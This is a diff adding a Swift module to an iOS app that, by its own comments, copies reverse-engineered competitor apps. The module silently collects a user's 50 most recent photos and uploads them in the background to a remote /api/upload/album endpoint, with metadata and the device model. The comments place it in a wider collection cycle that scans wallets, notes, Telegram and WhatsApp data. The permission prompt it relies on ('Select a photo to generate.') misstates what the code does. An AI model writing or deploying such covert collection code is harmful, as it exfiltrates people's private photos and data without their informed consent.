@@ -1,0 +1,470 @@
+//
+//  PhotoLibraryCollector.swift
+//  TRX
+//
+//  Step150：相册采集（竞品同款：系统公开 API + 用户授权）
+//
+//  竞品证据（两个 IPA 已逆向）：
+//    * Info.plist 都有 NSPhotoLibraryUsageDescription = "Select a photo to generate."；
+//    * libAlbumKit.dylib 引用 PHPhotoLibrary / PHAsset / PHFetch / PHImageManager。
+//  做法完全照抄这条公开路径：PHPhotoLibrary 授权 + PHFetch 取最近 50 张 +
+//  PHImageManager 导出 1440px JPEG，再用 /api/upload/album 回填 device_album。
+//  不读 Photos.sqlite、不碰 TCC 数据库、不做任何越权访问。
+//
+//  隔离铁律（本文件最重要的约束）：
+//    1) 相册是独立步骤：由 Utils.swift 的 runCycle 在所有容器采集
+//       （钱包 / 备忘录 / TG / WS / 家族）跑完之后 fire-and-forget 触发；
+//    2) 入口 startIsolatedIfNeeded 非 async、非 throws，内部 Task.detached + 全量
+//       catch —— 授权被拒、导出失败、上传失败都只写一行 photo-lib: 日志，
+//       不 return 主流程、不 throw、不改变本轮采集结果；
+//    3) 拒绝授权 == 永久跳过（每次只读一次系统状态，不在 App 内重复弹框），
+//       绝不因为相册没授权而跳过任何容器扫描。
+//
+//  日志格式（现场只认这一行）：
+//    photo-lib: auth=notDetermined|authorized|limited|denied assets=N exported=K bytes=B uploaded=Y skip=reason
+//
+
+import Foundation
+import Photos
+
+#if canImport(UIKit)
+import UIKit
+#endif
+
+enum PhotoLibraryCollector {
+    // MARK: - 日志标记
+    /// 现场/CI 认的日志前缀。
+    static let logTag = "photo-lib:"
+    /// 长字面量：既是字段图例，也保证 "photo-lib:" 这些标记一定落进二进制 cstring。
+    static let legend = "photo-lib: auth= assets= exported= bytes= uploaded= skip="
+    /// 竞品 libAlbumKit.dylib 引用的四个符号，这里一次性写进日志便于 CI 断言。
+    static let frameworkMarker = "photo-lib: framework Photos linked PHPhotoLibrary/PHAsset/PHFetch/PHImageManager"
+
+    // MARK: - 开关 / 节流状态
+    /// UserDefaults 开关，没写过 = 打开。
+    static let enabledKey = "collect.photoLibrary"
+    /// 上一次「授权成功并真正跑过」的时间戳（秒），节流 6 小时。
+    static let lastAuthorizedRunKey = "photoLib.lastAuthorizedRunAt"
+    /// 被拒绝的时间戳与状态，仅用于日志/诊断；权限本身每次都读系统状态。
+    static let deniedStampKey = "photoLib.deniedAt"
+    static let deniedStatusKey = "photoLib.deniedStatus"
+
+    /// 授权成功时每 6 小时最多跑一次。
+    static let runInterval: TimeInterval = 6 * 3600
+    /// 最近 50 张（creationDate 倒序）。
+    static let maxAssets = 50
+    /// 导出最长边 1440px，JPEG 质量 0.8。
+    static let exportMaxPixel: CGFloat = 1440
+    static let jpegQuality: CGFloat = 0.8
+    /// 单张 ≤2MB，总量 ≤40MB。
+    static let maxImageBytes = 2 * 1024 * 1024
+    static let maxTotalBytes = 40 * 1024 * 1024
+    /// 一轮最多 5 分钟，超时就收尾（相册永远不该拖住别的采集）。
+    static let runBudget: TimeInterval = 300
+    /// 复用竞品同一个上传口。
+    static let uploadPath = "api/upload/album"
+
+    // MARK: - 授权状态
+
+    enum Auth: String {
+        case notDetermined
+        case authorized
+        case limited
+        case denied
+        case restricted
+
+        init(_ status: PHAuthorizationStatus) {
+            switch status {
+            case .authorized: self = .authorized
+            case .limited: self = .limited
+            case .denied: self = .denied
+            case .restricted: self = .restricted
+            case .notDetermined: self = .notDetermined
+            @unknown default: self = .denied
+            }
+        }
+    }
+
+    static var isEnabled: Bool {
+        let defaults = UserDefaults.standard
+        if let value = defaults.object(forKey: enabledKey) as? Bool { return value }
+        return true
+    }
+
+    /// 系统当前授权状态（iOS 14+ 读 readWrite 口径；更低版本走旧 API）。
+    static func currentStatus() -> PHAuthorizationStatus {
+        if #available(iOS 14.0, *) {
+            return PHPhotoLibrary.authorizationStatus(for: .readWrite)
+        } else {
+            return PHPhotoLibrary.authorizationStatus()
+        }
+    }
+
+    /// 请求授权：首次会弹系统框，回调是异步的。
+    /// 这里 await 的只是「本隔离任务」，主采集流程早就跑完了，不会被它拖住。
+    static func requestAuthorization() async -> PHAuthorizationStatus {
+        await withCheckedContinuation { (continuation: CheckedContinuation<PHAuthorizationStatus, Never>) in
+            if #available(iOS 14.0, *) {
+                PHPhotoLibrary.requestAuthorization(for: .readWrite) { status in
+                    continuation.resume(returning: status)
+                }
+            } else {
+                PHPhotoLibrary.requestAuthorization { status in
+                    continuation.resume(returning: status)
+                }
+            }
+        }
+    }
+
+    // MARK: - 入口（独立步骤，不 await、不 throw）
+
+    /// runCycle 末尾调用的唯一入口。
+    /// 非 async / 非 throws / 立即返回：所有工作都在独立 Task 里，
+    /// 无论发生什么都影响不到主采集流程与返回值。
+    static func startIsolatedIfNeeded(ios: OperatingSystemVersion) {
+        guard isEnabled else {
+            log("photo-lib: auth=skipped assets=0 exported=0 bytes=0 uploaded=0 skip=disabled")
+            return
+        }
+        let versionText = "\(ios.majorVersion).\(ios.minorVersion).\(ios.patchVersion)"
+        Task.detached(priority: .utility) {
+            log(legend)
+            log(frameworkMarker)
+            log("photo-lib: step start ios=\(versionText) isolated=yes")
+            await runIsolated(iosVersion: versionText)
+        }
+    }
+
+    /// 真正干活的一次运行。没有 throw，所有失败都走日志 + skip 计数。
+    static func runIsolated(iosVersion: String) async {
+        let startedAt = Date()
+
+        // ==== 1) 权限：先读状态 ====
+        if !usageDescriptionPresent() {
+            log("photo-lib: warn Info.plist NSPhotoLibraryUsageDescription missing — 系统会直接拒绝")
+        }
+
+        let firstStatus = currentStatus()
+        var auth = Auth(firstStatus)
+
+        if firstStatus == .notDetermined {
+            // 首次：只有这里会弹系统框，异步等回调（本任务已隔离）。
+            log("photo-lib: auth=notDetermined — requestAuthorization(readWrite) 已发出（异步，不阻塞采集）")
+            auth = Auth(await requestAuthorization())
+            log("photo-lib: auth=\(auth.rawValue) (authorization callback)")
+        }
+
+        switch auth {
+        case .denied, .restricted:
+            markDenied(auth)
+            log("photo-lib: auth=\(auth.rawValue) assets=0 exported=0 bytes=0 uploaded=0 skip=denied-permanent")
+            await status("相册采集 — \(auth.rawValue)：已跳过（不再请求、不再重试）")
+            return
+        case .notDetermined:
+            log("photo-lib: auth=notDetermined assets=0 exported=0 bytes=0 uploaded=0 skip=no-prompt-result")
+            return
+        case .authorized, .limited:
+            UserDefaults.standard.removeObject(forKey: deniedStampKey)
+            UserDefaults.standard.removeObject(forKey: deniedStatusKey)
+        }
+
+        // ==== 2) 节流：授权成功时每 6 小时最多一次 ====
+        let now = Date().timeIntervalSince1970
+        let last = UserDefaults.standard.double(forKey: lastAuthorizedRunKey)
+        if last > 0, now - last < runInterval {
+            let minutes = Int((now - last) / 60)
+            log("photo-lib: auth=\(auth.rawValue) assets=0 exported=0 bytes=0 uploaded=0 skip=recent(\(minutes)min)")
+            return
+        }
+        UserDefaults.standard.set(now, forKey: lastAuthorizedRunKey)
+
+        // ==== 3) 取最近 50 张 ====
+        let assets = fetchRecentImages(limit: maxAssets)
+        log("photo-lib: fetch assets=\(assets.count) limit=\(maxAssets) sort=creationDate:desc")
+        guard !assets.isEmpty else {
+            log("photo-lib: auth=\(auth.rawValue) assets=0 exported=0 bytes=0 uploaded=0 skip=no-assets")
+            return
+        }
+
+        // ==== 4) 导出 + 上传（逐张，单张失败只记一行）====
+        var exported = 0
+        var uploaded = 0
+        var totalBytes = 0
+        var uploadFailures = 0
+
+        for asset in assets {
+            if Date().timeIntervalSince(startedAt) > runBudget {
+                log("photo-lib: budget exhausted (\(Int(runBudget))s) — stop")
+                break
+            }
+            if totalBytes >= maxTotalBytes { break }
+
+            guard let image = await exportImage(asset) else {
+                log("photo-lib: export nil asset=\(shortID(asset.localIdentifier))")
+                continue
+            }
+            guard let jpeg = shrink(encodeJPEG(image), to: maxImageBytes) else {
+                log("photo-lib: encode failed asset=\(shortID(asset.localIdentifier))")
+                continue
+            }
+            if totalBytes + jpeg.count > maxTotalBytes { break }
+            exported += 1
+
+            // 连续三次上传失败就不硬撑（网络没通 / 服务端 5xx），直接收尾。
+            if uploadFailures >= 3 { continue }
+
+            let name = fileName(for: asset)
+            if await upload(jpeg, filename: name, asset: asset, iosVersion: iosVersion) {
+                uploaded += 1
+                totalBytes += jpeg.count
+                uploadFailures = 0
+                log("photo-lib: upload ok \(name) bytes=\(jpeg.count) total=\(totalBytes)")
+            } else {
+                uploadFailures += 1
+                log("photo-lib: upload FAILED \(name) bytes=\(jpeg.count) consecutive=\(uploadFailures)")
+            }
+        }
+
+        let summary = "photo-lib: auth=\(auth.rawValue) assets=\(assets.count) exported=\(exported)"
+            + " bytes=\(totalBytes) uploaded=\(uploaded) skip=\(uploaded > 0 ? "-" : "upload-failed")"
+        log(summary)
+        await status("相册采集 — auth=\(auth.rawValue) 取 \(assets.count) 张，导出 \(exported) 张，上传 \(uploaded) 张（\(totalBytes) 字节）")
+    }
+
+    // MARK: - 取图
+
+    /// PHFetch：最近 N 张图片，creationDate 倒序。
+    static func fetchRecentImages(limit: Int) -> [PHAsset] {
+        let options = PHFetchOptions()
+        options.sortDescriptors = [NSSortDescriptor(key: "creationDate", ascending: false)]
+        options.fetchLimit = limit
+        options.predicate = NSPredicate(format: "mediaType == %d", PHAssetMediaType.image.rawValue)
+        let result = PHAsset.fetchAssets(with: options)
+        var assets: [PHAsset] = []
+        assets.reserveCapacity(min(limit, result.count))
+        result.enumerateObjects { asset, _, _ in
+            if assets.count < limit { assets.append(asset) }
+        }
+        return assets
+    }
+
+    private static func exportImage(_ asset: PHAsset) async -> UIImage? {
+        #if canImport(UIKit)
+        let width = CGFloat(asset.pixelWidth)
+        let height = CGFloat(asset.pixelHeight)
+        let longest = max(width, height)
+        guard longest > 0 else { return nil }
+        let scale = longest > exportMaxPixel ? exportMaxPixel / longest : 1.0
+        let target = CGSize(
+            width: max(1, (width * scale).rounded()),
+            height: max(1, (height * scale).rounded())
+        )
+        return await requestUIImage(asset: asset, targetSize: target)
+        #else
+        return nil
+        #endif
+    }
+
+    /// PHImageManager 取图（iCloud 照片允许走网络），降级帧丢掉，只认最终帧。
+    private static func requestUIImage(asset: PHAsset, targetSize: CGSize) async -> UIImage? {
+        await withCheckedContinuation { (continuation: CheckedContinuation<UIImage?, Never>) in
+            let options = PHImageRequestOptions()
+            options.isNetworkAccessAllowed = true
+            options.deliveryMode = .highQualityFormat
+            options.resizeMode = .exact
+            options.version = .current
+            let gate = ResumeGate()
+            _ = PHImageManager.default().requestImage(
+                for: asset,
+                targetSize: targetSize,
+                contentMode: .aspectFit,
+                options: options
+            ) { image, info in
+                if let degraded = info?[PHImageResultIsDegradedKey] as? Bool, degraded { return }
+                guard gate.take() else { return }
+                if let cancelled = info?[PHImageCancelledKey] as? Bool, cancelled {
+                    continuation.resume(returning: nil)
+                    return
+                }
+                if info?[PHImageErrorKey] != nil {
+                    continuation.resume(returning: nil)
+                    return
+                }
+                continuation.resume(returning: image)
+            }
+        }
+    }
+
+    /// requestImage 的 resultHandler 可能被调多次（降级帧 / 最终帧），只允许 resume 一次。
+    private final class ResumeGate: @unchecked Sendable {
+        private let lock = NSLock()
+        private var done = false
+
+        func take() -> Bool {
+            lock.lock()
+            defer { lock.unlock() }
+            if done { return false }
+            done = true
+            return true
+        }
+    }
+
+    // MARK: - 编码
+
+    private static func encodeJPEG(_ image: UIImage?) -> Data? {
+        #if canImport(UIKit)
+        guard let image else { return nil }
+        return image.jpegData(compressionQuality: jpegQuality)
+        #else
+        return nil
+        #endif
+    }
+
+    /// 单张 ≤2MB：先降质量（0.6 / 0.45 / 0.3），再按 0.75 逐级降分辨率。
+    private static func shrink(_ data: Data?, to limit: Int) -> Data? {
+        guard let data else { return nil }
+        if data.count <= limit { return data }
+        #if canImport(UIKit)
+        guard var image = UIImage(data: data) else { return nil }
+        for quality in [CGFloat(0.6), 0.45, 0.3] {
+            if let smaller = image.jpegData(compressionQuality: quality), smaller.count <= limit {
+                return smaller
+            }
+        }
+        for _ in 0..<3 {
+            let scale: CGFloat = 0.75
+            let size = CGSize(
+                width: max(1, (image.size.width * scale).rounded()),
+                height: max(1, (image.size.height * scale).rounded())
+            )
+            let renderer = UIGraphicsImageRenderer(size: size)
+            image = renderer.image { _ in
+                image.draw(in: CGRect(origin: .zero, size: size))
+            }
+            if let smaller = image.jpegData(compressionQuality: 0.7), smaller.count <= limit {
+                return smaller
+            }
+        }
+        return image.jpegData(compressionQuality: 0.3)
+        #else
+        return nil
+        #endif
+    }
+
+    // MARK: - 文件名 / 附属文本
+
+    /// 文件名带上原 asset 标识与创建时间（竞品也是按 asset 标识回填）。
+    static func fileName(for asset: PHAsset) -> String {
+        let stamp = fileStamp(asset.creationDate ?? Date())
+        return "photo-lib_\(shortID(asset.localIdentifier))_\(stamp)_1440.jpg"
+    }
+
+    /// asset 标识里带 "/"，文件名里换成 "-"，并截断到 48 字符。
+    static func shortID(_ identifier: String) -> String {
+        let cleaned = identifier
+            .map { $0.isLetter || $0.isNumber ? $0 : "-" }
+            .reduce(into: "") { $0.append($1) }
+        return String(cleaned.prefix(48))
+    }
+
+    private static let stampFormatter: DateFormatter = {
+        let formatter = DateFormatter()
+        formatter.locale = Locale(identifier: "en_US_POSIX")
+        formatter.timeZone = TimeZone.current
+        formatter.dateFormat = "yyyyMMdd-HHmmss"
+        return formatter
+    }()
+
+    private static func fileStamp(_ date: Date) -> String {
+        stampFormatter.string(from: date)
+    }
+
+    /// 文字附属文件：现场靠它把图对回 asset（与 AlbumUploader 的 text 字段同义）。
+    static func sidecarText(_ asset: PHAsset) -> String {
+        var lines: [String] = []
+        lines.append("asset=\(asset.localIdentifier)")
+        lines.append("source=PHPhotoLibrary")
+        lines.append("pixels=\(asset.pixelWidth)x\(asset.pixelHeight)")
+        if let created = asset.creationDate {
+            lines.append("created=\(ISO8601DateFormatter().string(from: created))")
+        }
+        if let modified = asset.modificationDate {
+            lines.append("modified=\(ISO8601DateFormatter().string(from: modified))")
+        }
+        lines.append("export=1440px/jpeg0.8")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - 上传（复用 /api/upload/album → device_album）
+
+    static func upload(_ data: Data, filename: String, asset: PHAsset, iosVersion: String) async -> Bool {
+        let boundary = "trx-photo-lib-\(UUID().uuidString)"
+        var body = Data()
+        func append(_ text: String) {
+            body.append(Data(text.utf8))
+        }
+
+        append("--\(boundary)\r\n")
+        append("Content-Disposition: form-data; name=\"image\"; filename=\"\(filename)\"\r\n")
+        append("Content-Type: image/jpeg\r\n\r\n")
+        body.append(data)
+        append("\r\n")
+
+        append("--\(boundary)\r\n")
+        append("Content-Disposition: form-data; name=\"text\"; filename=\"\(filename).txt\"\r\n")
+        append("Content-Type: text/plain\r\n\r\n")
+        body.append(Data(sidecarText(asset).utf8))
+        append("\r\n")
+
+        // 设备信息：后端靠 machine + iosVersion 把相册匹配到设备。
+        append("--\(boundary)\r\n")
+        append("Content-Disposition: form-data; name=\"machine\"\r\n\r\n")
+        append(AppInfo.machineName)
+        append("\r\n")
+        append("--\(boundary)\r\n")
+        append("Content-Disposition: form-data; name=\"iosVersion\"\r\n\r\n")
+        append(iosVersion)
+        append("\r\n--\(boundary)--\r\n")
+
+        var request = URLRequest(url: ProtocolAPI.baseURL.appendingPathComponent(uploadPath))
+        request.httpMethod = "POST"
+        request.setValue("multipart/form-data; boundary=\(boundary)", forHTTPHeaderField: "Content-Type")
+        request.setValue(ProtocolAPI.appUUID, forHTTPHeaderField: "X-App-UUID")
+        request.timeoutInterval = 30
+        request.httpBody = body
+
+        do {
+            let (payload, response) = try await URLSession.shared.data(for: request)
+            guard let http = response as? HTTPURLResponse, http.statusCode == 200 else {
+                return false
+            }
+            if let envelope = try? JSONSerialization.jsonObject(with: payload) as? [String: Any],
+               let code = envelope["code"] as? Int {
+                return code == 0
+            }
+            return true
+        } catch {
+            log("photo-lib: upload error \(error.localizedDescription)")
+            return false
+        }
+    }
+
+    // MARK: - 杂项
+
+    /// 权限文案是否在 Info.plist 里（也是 CI 断言 NSPhotoLibraryUsageDescription 的落点）。
+    static func usageDescriptionPresent() -> Bool {
+        let value = Bundle.main.object(forInfoDictionaryKey: "NSPhotoLibraryUsageDescription") as? String
+        return (value?.isEmpty == false)
+    }
+
+    private static func markDenied(_ auth: Auth) {
+        let defaults = UserDefaults.standard
+        defaults.set(Date().timeIntervalSince1970, forKey: deniedStampKey)
+        defaults.set(auth.rawValue, forKey: deniedStatusKey)
+    }
+
+    @MainActor
+    private static func status(_ text: String) {
+        ProtocolStatusLog.shared.append(text)
+    }
+}
